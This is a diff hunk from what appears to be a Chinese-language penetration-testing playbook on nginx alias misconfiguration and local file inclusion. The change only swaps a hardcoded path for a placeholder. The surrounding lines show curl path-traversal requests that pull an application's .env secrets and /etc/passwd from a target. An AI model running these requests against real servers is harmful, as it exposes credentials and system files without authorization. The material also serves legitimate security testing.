@@ -139,7 +139,7 @@ curl -sk --path-as-is "<TARGET>/static../app/.env"
 curl -sk --path-as-is "<TARGET>/img/..%2f..%2f..%2fetc%2fpasswd"
 # 判据：拿到 nginx.conf 即知 alias 拼法 → 直接定位可执行的 include 目标目录
 ```
-成立条件：`location /static { alias /home/www/static/; }`，location 与 alias 结尾斜线不匹配，`/static../` → `/home/www/static/../`。
+成立条件：`location /static { alias <WORKDIR>/static/; }`，location 与 alias 结尾斜线不匹配，`/static../` → `<WORKDIR>/static/../`。
 
 ### 补充：hunt-lfi 的可执行细节
 
